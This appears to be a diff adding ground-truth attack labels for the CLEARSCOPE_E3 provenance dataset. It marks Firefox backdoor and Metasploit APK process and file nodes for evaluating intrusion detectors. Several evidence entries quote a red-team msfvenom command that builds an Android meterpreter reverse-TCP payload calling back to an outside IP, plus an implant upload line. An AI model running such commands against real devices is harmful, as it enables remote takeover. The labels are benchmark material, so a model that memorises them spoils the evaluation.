@@ -1,0 +1,263 @@
+# L0 nodes of CLEARSCOPE_E3 (layered ground truth; see README.md).
+#
+# node_uuid            DARPA CDM uuid; with node_type, the node's identity
+# index_id             PIDSMaker node id; valid only for the database version given in README.md
+# node_type            P (process) | F (file) | N (netflow)
+# attacks              attack ids (README.md lists them with their report sections)
+# compromise_time      ns since the epoch (CDM timestamp, UTC); 0 = malicious from first appearance
+# compromise_time_iso  the same time in ISO 8601 UTC; null when compromise_time is 0
+# content              process command (or path) | file path | "src->dst" netflow addresses; may be empty
+# evidence             free text: why this node is an attack node. Page numbers (p.N) are the page
+#                      labels printed in the report. Other numbers that identify nodes are index_ids.
+
+- node_uuid: 00000000-0000-0000-0000-0000002AC72E
+  index_id: 282354
+  node_type: P
+  attacks: [Firefox_Backdoor_Drakon_0411]
+  compromise_time: 1523470800000000000
+  compromise_time_iso: '2018-04-11T18:20:00.000000000Z'
+  content: org.mozilla.fennec_firefox_dev
+  evidence: |
+    Firefox_Backdoor_Drakon_0411 (report §3.6)
+    Indicator: Firefox, session A3, active at 18:20Z
+    Report:
+    p.14: "1420 shell A3"
+    p.14: "1422 elevate /data/data/org.mozilla.fennec_firefox_dev/shared_files"
+    Data: the only Firefox instance with events in 18:20–18:21Z (1,720 events); it writes shared_files at 18:22:06Z
+
+    Note: Firefox restarts often on this device, and in each report minute exactly one Firefox instance has events, so the session resolves to one process node. compromise_time is the report minute, so only the post-exploit part of the instance feeds L1-L3.
+- node_uuid: 00000000-0000-0000-0000-00000108B5A2
+  index_id: 288343
+  node_type: P
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: com.metasploit.stage
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: com.metasploit.stage
+    Report:
+    p.43: "msfvenom -p android/meterpreter/reverse_tcp LHOST=53.157.70.118 LPORT=80 R > app.apk"
+    p.43: "1028 Install MsgApp (metasploit apk)"
+    Data (first .. last event, UTC): 14:30:08 .. 14:38:33
+
+    Note: com.metasploit.stage is the package name msfvenom gives every Android payload it builds, so no benign process can carry it; every instance in the attack window is labeled. This run has no matching report line; it is labeled because the process is attacker-made, not because of timing.
+- node_uuid: 00000000-0000-0000-0000-00000108BB7E
+  index_id: 288345
+  node_type: P
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: com.metasploit.stage
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: com.metasploit.stage
+    Report:
+    p.43: "msfvenom -p android/meterpreter/reverse_tcp LHOST=53.157.70.118 LPORT=80 R > app.apk"
+    p.43: "1028 Install MsgApp (metasploit apk)"
+    Data (first .. last event, UTC): 14:39:21 .. 14:44:05
+
+    Note: com.metasploit.stage is the package name msfvenom gives every Android payload it builds, so no benign process can carry it; every instance in the attack window is labeled. This run has no matching report line; it is labeled because the process is attacker-made, not because of timing.
+- node_uuid: 00000000-0000-0000-0000-00000108CB1E
+  index_id: 288346
+  node_type: P
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: com.metasploit.stage
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: com.metasploit.stage
+    Report:
+    p.43: "msfvenom -p android/meterpreter/reverse_tcp LHOST=53.157.70.118 LPORT=80 R > app.apk"
+    p.43: "1028 Install MsgApp (metasploit apk)"
+    Data (first .. last event, UTC): 14:44:47 .. 14:54:00
+
+    Note: com.metasploit.stage is the package name msfvenom gives every Android payload it builds, so no benign process can carry it; every instance in the attack window is labeled. This run has no matching report line; it is labeled because the process is attacker-made, not because of timing.
+- node_uuid: 00000000-0000-0000-0000-00000108E09A
+  index_id: 288347
+  node_type: P
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: com.metasploit.stage
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: com.metasploit.stage
+    Report:
+    p.43: "msfvenom -p android/meterpreter/reverse_tcp LHOST=53.157.70.118 LPORT=80 R > app.apk"
+    p.43: "1028 Install MsgApp (metasploit apk)"
+    p.43: "1112 session started"
+    Data (first .. last event, UTC): 14:54:35 .. 15:22:56; writes files/met.jar and files/met.dex (meterpreter stage)
+
+    Note: com.metasploit.stage is the package name msfvenom gives every Android payload it builds, so no benign process can carry it; every instance in the attack window is labeled.
+- node_uuid: 00000000-0000-0000-0000-00000108F22E
+  index_id: 288348
+  node_type: P
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: com.metasploit.stage
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: com.metasploit.stage
+    Report:
+    p.43: "msfvenom -p android/meterpreter/reverse_tcp LHOST=53.157.70.118 LPORT=80 R > app.apk"
+    p.43: "1028 Install MsgApp (metasploit apk)"
+    p.43: "1112 session started"
+    Data (first .. last event, UTC): 15:42:13 .. 15:47:09
+
+    Note: com.metasploit.stage is the package name msfvenom gives every Android payload it builds, so no benign process can carry it; every instance in the attack window is labeled.
+- node_uuid: 00000000-0000-0000-0000-000001090D86
+  index_id: 288349
+  node_type: P
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: com.metasploit.stage
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: com.metasploit.stage
+    Report:
+    p.43: "msfvenom -p android/meterpreter/reverse_tcp LHOST=53.157.70.118 LPORT=80 R > app.apk"
+    p.43: "1028 Install MsgApp (metasploit apk)"
+    p.43: "1112 session started"
+    Data (first .. last event, UTC): 15:49:39 .. 15:57:43
+
+    Note: com.metasploit.stage is the package name msfvenom gives every Android payload it builds, so no benign process can carry it; every instance in the attack window is labeled. This run has no matching report line; it is labeled because the process is attacker-made, not because of timing.
+- node_uuid: 00000000-0000-0000-0000-0000010959B2
+  index_id: 288350
+  node_type: P
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: com.metasploit.stage
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: com.metasploit.stage
+    Report:
+    p.43: "1303 Install MetaApp"
+    Data (first .. last event, UTC): 17:12:15 (one burst)
+
+    Note: com.metasploit.stage is the package name msfvenom gives every Android payload it builds, so no benign process can carry it; every instance in the attack window is labeled.
+- node_uuid: 00000000-0000-0000-0000-0000002740D6
+  index_id: 290186
+  node_type: P
+  attacks: [Firefox_Backdoor_Drakon_0411]
+  compromise_time: 1523469300000000000
+  compromise_time_iso: '2018-04-11T17:55:00.000000000Z'
+  content: org.mozilla.fennec_firefox_dev
+  evidence: |
+    Firefox_Backdoor_Drakon_0411 (report §3.6)
+    Indicator: Firefox, session A1, active at 17:55Z
+    Report:
+    p.13: "1355 Browsed Firefox to www.mit.gov.jo, success with connection A1"
+    p.14: "1403 lost connection"
+    Data: the only Firefox instance with events in 17:55–17:56Z (1,952 events); its last event is 18:02:48Z, 12 s before "1403 lost connection"
+
+    Note: Firefox restarts often on this device, and in each report minute exactly one Firefox instance has events, so the session resolves to one process node. compromise_time is the report minute, so only the post-exploit part of the instance feeds L1-L3.
+- node_uuid: 00000000-0000-0000-0000-00000029A812
+  index_id: 290333
+  node_type: P
+  attacks: [Firefox_Backdoor_Drakon_0411]
+  compromise_time: 1523470500000000000
+  compromise_time_iso: '2018-04-11T18:15:00.000000000Z'
+  content: org.mozilla.fennec_firefox_dev
+  evidence: |
+    Firefox_Backdoor_Drakon_0411 (report §3.6)
+    Indicator: Firefox, session A2, active at 18:15Z
+    Report:
+    p.14: "1415 shell A2"
+    p.14: "1416 lost connection"
+    Data: the only Firefox instance with events in 18:15–18:16Z (1,322 events); lifetime 18:13:07–18:19:04Z
+
+    Note: Firefox restarts often on this device, and in each report minute exactly one Firefox instance has events, so the session resolves to one process node. compromise_time is the report minute, so only the post-exploit part of the instance feeds L1-L3.
+- node_uuid: EE6D86F0-A990-EB87-2991-533600DE199E
+  index_id: 353968
+  node_type: F
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: /data/local/tmp/MsgApp-instr.apk
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: /data/local/tmp/MsgApp-instr.apk
+    Report:
+    p.43: "Generate MsgApp from metasploit and have it instrumented"
+    p.43: "1028 Install MsgApp (metasploit apk)"
+    p.44: "Installed application /data/local/tmp/MsgApp.apk"
+    Data (first .. last event, UTC): read by com.android.defcontainer (the installer) 14:28:34 .. 15:57:40
+
+    Note: Attacker-built install package, added by the annotator's decision (2026-10-07). The report names /data/local/tmp/MsgApp.apk; the data has MsgApp-instr.apk, the instrumented build the report mentions.
+- node_uuid: F9555EE0-E43D-AFB8-D9E2-6F4DD93AC62A
+  index_id: 353976
+  node_type: F
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: /data/app/com.metasploit.stage-1/base.apk
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: /data/app/com.metasploit.stage-1/base.apk
+    Report:
+    p.43: "1028 Install MsgApp (metasploit apk)"
+    p.43: "1303 Install MetaApp"
+    Data (first .. last event, UTC): opened by system_server (the installer) 17:07:55 .. 17:21:49
+- node_uuid: 2A9F0899-B643-4207-AF9F-8D556C5A6E80
+  index_id: 353984
+  node_type: F
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: /data/app/com.metasploit.stage-2/base.apk
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: /data/app/com.metasploit.stage-2/base.apk
+    Report:
+    p.43: "1303 Install MetaApp"
+    Data (first .. last event, UTC): opened by system_server at 17:17:14 (reinstall)
+- node_uuid: C969B586-F606-DF71-5EBE-8064CB162330
+  index_id: 354168
+  node_type: F
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: /data/local/tmp/MsgApp2-instr.apk
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: /data/local/tmp/MsgApp2-instr.apk
+    Report:
+    none
+    Data (first .. last event, UTC): read by com.android.defcontainer once, at 15:27:52
+
+    Note: Attacker-built install package, added by the annotator's decision (2026-10-07). It has no report line; it is labeled because it is an attacker-built APK.
+- node_uuid: B1EC1491-3A47-3C3A-B2B6-B5BD0B8FB6FC
+  index_id: 354689
+  node_type: F
+  attacks: [Metasploit_APK_0413]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: /data/local/tmp/MetaApp.apk
+  evidence: |
+    Metasploit_APK_0413 (report §5.1)
+    Indicator: /data/local/tmp/MetaApp.apk
+    Report:
+    p.43: "1303 Install MetaApp"
+    p.43: "1305 Install MetaApp"
+    Data (first .. last event, UTC): read by com.android.defcontainer 17:02:53 .. 17:17:15
+
+    Note: Attacker-built install package, added by the annotator's decision (2026-10-07).
+- node_uuid: A84C42A4-1282-5AD6-0D5E-921C9E05A32C
+  index_id: 362801
+  node_type: F
+  attacks: [Firefox_Backdoor_Drakon_0411]
+  compromise_time: 0
+  compromise_time_iso: null
+  content: /data/data/org.mozilla.fennec_firefox_dev/shared_files
+  evidence: |
+    Firefox_Backdoor_Drakon_0411 (report §3.6)
+    Indicator: /data/data/org.mozilla.fennec_firefox_dev/shared_files
+    Report:
+    p.14: "A3>putfile ./deploy/archive/drakon.android.arm32_140.57.183.17 shared_files"
+    p.14: "1422 elevate /data/data/org.mozilla.fennec_firefox_dev/shared_files"
+    Data: written and opened once, by 282354, at 18:22:06Z
